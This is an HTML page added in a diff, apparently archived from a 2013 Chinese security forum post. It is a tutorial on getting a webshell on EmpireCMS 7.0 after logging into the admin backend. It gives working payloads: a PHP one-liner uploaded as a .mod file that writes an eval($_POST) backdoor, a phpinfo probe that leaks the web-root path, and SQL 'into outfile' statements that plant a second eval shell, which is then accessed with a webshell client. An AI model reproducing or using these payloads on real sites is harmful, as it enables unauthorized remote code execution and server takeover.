@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>帝国CMS 7.0后台拿shell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>帝国CMS 7.0后台拿shell</h1>
+
+<div class="meta">
+
+作者：0xTback
+
+<br>
+
+发布时间：2013-05-09 15:15:57
+
+<br>
+
+浏览：10168
+
+&nbsp;&nbsp;
+
+评论：41
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">帝国CMS 7.0后台拿shell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-05-09 15:15:57</span>
+<span class="meta_comments"><a href="articles-22770.html#comments">41</a></span>
+                        <span class="meta_author"><a href="members-profile-6271.html" title="0xTback" rel="author" class="article-meta-data"><i class="fa fa-user"></i>0xTback</a></span>
+                        <span class="meta_eyes">10168</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">小菜初到t00ls，很喜欢t00ls的技术交流氛围，此文章没啥技术含量，大牛勿喷，也勿踩，以后会为大家写更好的文章，希望大家支持~！！<br>
+<br>
+谢谢~！！<br>
+<br>
+这次是测试的帝国CMS7.0后台拿shell，发现后台可上传mod后缀的PHP文件并执行里面的php代码。<br>
+<br>
+进入后台~！<br>
+<br>
+<br>
+<br>
+<br>
+方法一：<br>
+<br>
+系统——数据表与系统模型——管理数据表<br>
+<br>
+再随意选择一个数据表，打开对应数据表的“管理系统模型”如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050915101ad8ffa7a94e51ee.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050915101ad8ffa7a94e51ee.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+“导入系统模型”，可进入“LoadInM.php”页面，如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305091511e64e33a76c2f1072.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305091511e64e33a76c2f1072.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+在本地新建一个文件，文本内容为&lt;?fputs(fopen("x.php","w"),"&lt;?eval(\$_POST[cmd]);?&gt;")?&gt; 再命名为1.php.mod，<br>
+导入这个mod文件，即执行里面的php代码，在ecmsmod.php的相同目录下生产x.php的一句话木马文件。<br>
+<br>
+可以从导入系统模型源文件中查看到ecmsmod.php的路径，如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305091511278da3034720ab3c.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305091511278da3034720ab3c.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+方法二:<br>
+<br>
+在本地新建一个info.php（任意php文件）其源码内容为&lt;?php phpinfo();?&gt;，再重名名为info.php.mod，将此文件按照方法一导入<br>
+系统模型，即可执行info.php.mod的代码并显示在页面上，迅速查看源码即可得知网站根目录的绝对路径,如图：<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305091511eadf286b1288642b.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305091511eadf286b1288642b.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/1305091511d82fcf0d58158385.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/1305091511d82fcf0d58158385.gif" class="size-full visible animated" width="480px"></a></div><br>
+info.php.mod的源码<br>
+<br>
+然后<br>
+<br>
+系统——备份与恢复数据——执行SQL语句<br>
+<br>
+在执行SQL语句框中输入如下代码：<br>
+<br>
+create table temp (cmd text not null);<br>
+<br>
+insert into temp (cmd) values('&lt;?php eval($_POST[x])?&gt;');<br>
+<br>
+select cmd from temp into outfile 'c://ecms//z.php';<br>
+<br>
+drop table if exists temp；<br>
+<br>
+即可在网站根目录生成z.php<br>
+<br>
+<br>
+菜刀连接即可~！<br>
+<br>
+<br>
+漏洞证明：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050915111c5ce79efdce24e9.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050915111c5ce79efdce24e9.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1305/13050915115f89d65a3f2bebcc.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1305/13050915115f89d65a3f2bebcc.gif" class="size-full visible animated" width="480px"></a></div><br>
+完毕~！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/71_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6271.html"><span>0xTback</span></a><span class="posts">15篇文章</span><span class="posts">555篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
